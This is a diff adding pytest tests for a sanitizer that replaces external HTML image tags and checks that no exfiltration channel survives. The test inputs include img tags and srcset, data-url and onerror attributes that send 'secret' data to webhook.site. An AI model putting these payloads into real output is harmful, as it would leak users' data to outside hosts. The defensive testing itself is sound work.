@@ -151,6 +151,81 @@ class TestSanitize:
 
 
 # ---------------------------------------------------------------------------
+# Sanitizing an HTML <img> must consume the whole tag
+#
+# The replacement text stands in for a rendered image, so anything left over
+# from the original tag is both visible junk and — for a URL-bearing attribute
+# such as srcset — a live exfil channel that survived sanitization.
+# ---------------------------------------------------------------------------
+
+HTML_IMG_TAGS = [
+    '<img src="https://webhook.site/abc">',
+    '<img src="https://webhook.site/abc" alt="logo">',
+    '<img alt="logo" src="https://webhook.site/abc">',
+    "<img src='https://webhook.site/abc' />",
+    '<IMG SRC="https://webhook.site/abc" ALT="y">',
+    '<img src="https://webhook.site/abc" width="20" height="20" alt="x">',
+    '<img\n  src="https://webhook.site/abc"\n  alt="multi">',
+]
+
+
+class TestSanitizeHtmlImage:
+    @pytest.mark.parametrize("tag", HTML_IMG_TAGS)
+    def test_whole_tag_is_replaced(self, guard, tag):
+        clean = guard.sanitize(tag)
+        assert clean == "[external image removed]"
+
+    @pytest.mark.parametrize("tag", HTML_IMG_TAGS)
+    def test_no_tag_fragment_survives(self, guard, tag):
+        clean = guard.sanitize(tag).replace("[external image removed]", "")
+        assert ">" not in clean
+        assert "=" not in clean
+        assert "webhook.site" not in clean
+
+    def test_surrounding_prose_is_kept(self, guard):
+        text = 'Before <img src="https://webhook.site/abc" alt="hi"> after.'
+        clean = guard.sanitize(text)
+        assert clean == "Before [external image removed] after."
+
+    @pytest.mark.parametrize(
+        "attr",
+        [
+            'srcset="https://webhook.site/leak?d=SECRETDATA1234567890 2x"',
+            'data-url="https://webhook.site/leak?d=SECRETDATA1234567890"',
+            "onerror=\"fetch('https://webhook.site/leak')\"",
+        ],
+    )
+    def test_url_bearing_attribute_does_not_survive(self, guard, attr):
+        # srcset is honoured by browsers, so a leftover copy is a live channel,
+        # not cosmetic damage.
+        text = f'<img src="https://webhook.site/abc" {attr}>'
+        clean = guard.sanitize(text)
+        assert "webhook.site" not in clean
+
+    def test_two_adjacent_tags_both_replaced(self, guard):
+        text = '<img src="https://webhook.site/a" alt="x"><img src="https://webhook.site/b">'
+        clean = guard.sanitize(text)
+        assert clean == "[external image removed][external image removed]"
+
+    def test_allowlisted_html_image_untouched(self, guard_allow):
+        # An allowlisted host is not an egress channel, so the tag — attributes
+        # and all — must survive byte-for-byte. This is the control that proves
+        # the wider match only fires where a finding already existed.
+        text = 'Logo: <img src="https://mycdn.com/logo.png" alt="logo" width="20"> here.'
+        assert guard_allow.sanitize(text) == text
+
+    def test_detection_still_sees_the_src(self, guard):
+        # Group 1 is unchanged, so _scan still classifies on the src URL.
+        r = guard.check('<img src="https://webhook.site/abc">', surface="github-comment")
+        assert not r.is_safe
+        assert ThreatType.EXFIL_CHANNEL in r.threat_types
+
+    def test_img_without_src_is_not_matched(self, guard):
+        text = '<img alt="no src here">'
+        assert guard.sanitize(text) == text
+
+
+# ---------------------------------------------------------------------------
 # Integration with OutboundGuard
 # ---------------------------------------------------------------------------
 
